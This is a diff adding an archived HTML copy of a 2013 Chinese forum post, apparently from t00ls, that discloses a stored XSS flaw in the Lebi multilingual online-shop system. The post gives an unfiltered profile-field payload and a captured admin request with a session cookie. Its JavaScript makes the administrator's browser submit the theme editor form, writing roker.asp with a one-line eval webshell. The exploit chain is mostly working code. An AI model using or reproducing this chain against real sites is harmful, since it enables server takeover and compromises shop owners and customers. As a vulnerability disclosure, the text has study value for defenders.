@@ -1,0 +1,187 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>乐彼多语言网上商店系统 储存型 xss</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>乐彼多语言网上商店系统 储存型 xss</h1>
+
+<div class="meta">
+
+作者：roker
+
+<br>
+
+发布时间：2013-11-12 15:33:03
+
+<br>
+
+浏览：4221
+
+&nbsp;&nbsp;
+
+评论：18
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">乐彼多语言网上商店系统 储存型 xss</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-11-12 15:33:03</span>
+<span class="meta_comments"><a href="articles-24844.html#comments">18</a></span>
+                        <span class="meta_author"><a href="members-profile-6461.html" title="roker" rel="author" class="article-meta-data"><i class="fa fa-user"></i>roker</a></span>
+                        <span class="meta_eyes">4221</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">乐彼多语言网上商店系统 储存型 xss <br>
+<br>
+彩笔文。。大牛绕道。。<br>
+<br>
+user/Profile.aspx<br>
+没有过滤 html标签<br>
+ 修改资料 填写 "&gt;&lt;script&gt;alert(0)&lt;/script&gt;<br>
+管理 员后台打开 会员列表就会触发<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1311/131112152817bcc0ff887fd90a.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1311/131112152817bcc0ff887fd90a.jpg" class="size-full visible animated" width="480px"></a></div><br>
+后台可以编辑 文件<br>
+ 抓包得到<div id="code0"><pre><code class="vb">Host: xxxxxi.cn<br>
+User-Agent: Mozilla/5.0 (Windows; U; Windows NT 5.1; zh-CN; rv:1.9.2) Gecko/20100115 Firefox/3.6<br>
+Accept: application/json, text/javascript, */*; q=0.01<br>
+Accept-Language: zh-cn,zh;q=0.5<br>
+Accept-Encoding: gzip,deflate<br>
+Accept-Charset: GB2312,utf-8;q=0.7,*;q=0.7<br>
+Keep-Alive: 115<br>
+Connection: keep-alive<br>
+Content-Type: application/x-www-form-urlencoded; charset=UTF-8<br>
+X-Requested-With: XMLHttpRequest<br>
+Referer: [url]http://xxxx.cn/admin/theme/skin_edit.aspx?tid=11&amp;id=0[/url]<br>
+Content-Length: 72<br>
+Cookie: ASP.NET_SessionId=d3qcv0qequrzzcwznzclvmz5; CheckCodef=35446; Master=id=2&amp;hash=098f6bcd4621d373cade4e832627b4f6&amp;name=test; AdminLoginError=; saveusername=1; AdminUserName=test; Menu=top=5&amp;left=61<br>
+X-Forwarded-For: [url]www.baidu.com[/url]<br>
+Pragma: no-cache<br>
+Cache-Control: no-cache<br>
+Name=a&amp;IsPage=0&amp;Code=a&amp;Path_Skin=a&amp;PageName=a.asp&amp;SkinContent=内容&amp;Theme_id=11</code></pre></div>构造 js如下。。<div id="code1"><pre><code>thisTHost = top.location.hostname;<br>
+thisTHost = "http://" + thisTHost + "/admin/theme/skin_edit.aspx?tid=11&amp;id=0";<br>
+function PostSubmit(url, data,name, msg) { <br>
+&nbsp; &nbsp; var postUrl = url;<br>
+&nbsp; &nbsp; var postData = data; <br>
+&nbsp; &nbsp; var nameData = name; <br>
+&nbsp; &nbsp; var msgData = msg; <br>
+&nbsp; &nbsp; var ExportForm = document.createElement("FORM"); <br>
+&nbsp; &nbsp; document.body.appendChild(ExportForm); <br>
+&nbsp; &nbsp; ExportForm.method = "POST"; <br>
+&nbsp; &nbsp; var newElement = document.createElement("input"); <br>
+&nbsp; &nbsp; newElement.setAttribute("name", "name"); <br>
+&nbsp; &nbsp; newElement.setAttribute("type", "hidden"); <br>
+&nbsp; &nbsp; var newElement2 = document.createElement("input"); <br>
+&nbsp; &nbsp; newElement2.setAttribute("name", "PageName"); <br>
+&nbsp; &nbsp; newElement2.setAttribute("type", "hidden"); <br>
+&nbsp; &nbsp; var newElement3 = document.createElement("input"); <br>
+&nbsp; &nbsp; newElement3.setAttribute("name", "SkinContent"); <br>
+&nbsp; &nbsp; newElement3.setAttribute("type", "hidden"); <br>
+&nbsp; &nbsp; ExportForm.appendChild(newElement); <br>
+&nbsp; &nbsp; ExportForm.appendChild(newElement2); <br>
+&nbsp; &nbsp; newElement.value = postData;<br>
+&nbsp; &nbsp; newElement2.value = nameData; <br>
+&nbsp; &nbsp; newElement3.value = msgData;<br>
+&nbsp; &nbsp; ExportForm.action = postUrl; <br>
+&nbsp; &nbsp; ExportForm.submit(); <br>
+};<br>
+PostSubmit(thisTHost,"a&amp;IsPage=0&amp;Code=a&amp;Path_Skin=a","roker.asp","%3C%25eval+request(123)%25%3E%0D%0A&amp;Theme_id=11");</code></pre></div>这样，管理员 登入后台打开会员列表 就会生成 roker.asp 一句话木马。。。。</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/64/61_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6461.html"><span>roker</span></a><span class="posts">7篇文章</span><span class="posts">62篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
